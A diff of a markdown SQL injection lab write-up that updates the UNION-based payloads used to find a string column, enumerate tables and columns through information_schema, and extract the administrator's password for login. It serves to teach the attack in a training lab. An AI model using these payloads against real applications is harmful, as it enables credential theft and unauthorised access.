@@ -54,19 +54,17 @@ SQL Injection is a vulnerability where an attacker can interfere with the querie
 *   *Syntax Note:* Since this is likely MSSQL or MySQL, the comment `#` failed, so we used `--+` (dash, dash, space) to comment out the rest of the query.
 
 **2. Find Text Column:**
-*   Payload: `' UNION SELECT 'abc', NULL--+` (or `NULL, 'abc'`)
-*   Result: Confirmed which column allows string data. *(Update this line after you test it)*
+*   Payload: `' UNION SELECT NULL, 'abc'--+`
+*   Result: Confirmed the 2nd column allows string data. (Note: An error occurred when we put 'abc' in the 1st column, meaning the 1st column is an Integer).
 
 **3. Enumerate Table Names:**
-*   Payload: `' UNION SELECT table_name, NULL FROM information_schema.tables--+`
-*   Result: Found a table named `users_xxxxxx` (e.g., `users_vqgqzu`).
+*   Payload: `' UNION SELECT NULL, table_name FROM information_schema.tables--+`
+*   Result: Found a table named `users_ptvrzb`.
 
 **4. Enumerate Column Names:**
-*   Payload: `' UNION SELECT column_name, NULL FROM information_schema.columns WHERE table_name = 'users_xxxxxx'--+`
-*   Result: Found columns like `username_yyyy` and `password_zzzz`.
+*   Payload: `' UNION SELECT NULL, column_name FROM information_schema.columns WHERE table_name = 'users_ptvrzb'--+`
+*   Result: Found columns `username_gykwkk` and `password_aelnpr`.
 
 **5. Extract Data & Login:**
-*   Payload: `' UNION SELECT username_yyyy, password_zzzz FROM users_xxxxxx--+`
+*   Payload: `' UNION SELECT NULL, password_aelnpr FROM users_ptvrzb WHERE username_gykwkk = 'administrator'--+`
 *   Result: Extracted admin credentials and logged in to solve the lab.
-
- "Both columns returned 'abc', meaning both are text columns."
